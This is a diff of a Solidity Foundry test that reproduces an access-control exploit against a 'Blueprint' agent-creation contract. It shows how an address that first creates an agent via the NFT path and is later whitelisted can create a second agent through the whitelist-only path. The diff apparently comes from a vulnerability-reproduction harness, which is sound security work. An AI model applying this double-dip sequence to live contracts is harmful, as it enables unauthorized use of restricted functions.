@@ -5,56 +5,47 @@ import "./ExhibitHarness.sol";
 import "../MockERC721.sol";
 
 contract Exploit_96_L15_r1 is ExhibitHarness {
-    MockERC721 internal nft;
-    address internal attacker = address(0xA11CE0);
-
-    bytes32 internal constant PROJECT_1 = keccak256("project-1");
-    bytes32 internal constant PROJECT_2 = keccak256("project-2");
-    string internal constant PROPOSAL = "base64Proposal";
-    string internal constant SERVER = "https://app.crestal.network";
-
-    function _setup() private {
+    function _setupNFT(address attacker) private returns (MockERC721 nft) {
         nft = new MockERC721();
-
-        blueprint.setNFTContractAddress(address(nft));
-        blueprint.addWhitelistAddress(attacker);
-
         nft.mint(attacker, 1);
         nft.mint(attacker, 2);
-
-        _attacker(attacker);
-        _protocol(address(blueprint));
-        _measureToken(address(mockToken));
-        _impact("token_decimals", 18);
-    }
-
-    function _status(address user) private view returns (uint8) {
-        return uint8(blueprint.whitelistUsers(user));
+        blueprint.setNFTContractAddress(address(nft));
     }
 
     function exploit() internal override {
-        _setup();
+        _impact("token_decimals", 18);
+        _impact("cond_admin_action", 1);
 
-        bytes memory data = abi.encodeWithSignature(
-            "createAgentWithNFT(bytes32,string,address,string,uint256)",
-            PROJECT_1,
-            PROPOSAL,
-            address(0),
-            SERVER,
-            1
+        address attacker = address(0xA11CE);
+        _attacker(attacker);
+
+        _setupNFT(attacker);
+
+        bytes32 pid1 = bytes32(uint256(1));
+        bytes32 pid2 = bytes32(uint256(2));
+
+        vm.prank(attacker);
+        bytes32 req1 = blueprint.createAgentWithNFT(
+            pid1, "proposal1", address(0), "server", 1
         );
+        assertTrue(req1 != bytes32(0), "first agent creation failed");
 
-        vm.prank(attacker);
-        bool ok = _bypass("whitelistedUserUsesNFTpath", address(blueprint), data);
-        assertTrue(ok, "bypass failed");
+        // Owner promotes the same address after it already created an agent via NFT path.
+        blueprint.addWhitelistAddress(attacker);
 
-        // Whitelist status must remain Issued (1), not Pickup (2).
-        assertEq(_status(attacker), 1, "whitelist status changed");
+        bytes memory data = abi.encodeWithSelector(
+            blueprint.createAgentWithWhitelistUsers.selector,
+            pid2,
+            "proposal2",
+            address(0),
+            "server",
+            2
+        );
+        bool ok = _bypass("whitelistedDoubleDip", address(blueprint), data);
+        assertTrue(ok, "whitelist double-dip bypass failed");
 
-        // Attacker can still use the whitelist-only path with a second NFT.
-        vm.prank(attacker);
-        blueprint.createAgentWithWhitelistUsers(PROJECT_2, PROPOSAL, address(0), SERVER, 2);
-
-        assertEq(_status(attacker), 2, "whitelist path did not mark pickup");
+        bytes32 req2 = blueprint.getLatestDeploymentRequestID(attacker);
+        assertTrue(req2 != bytes32(0) && req2 != req1, "second agent was not created");
+        assertEq(blueprint.totalDeploymentRequest(), 2, "expected two deployment requests");
     }
 }
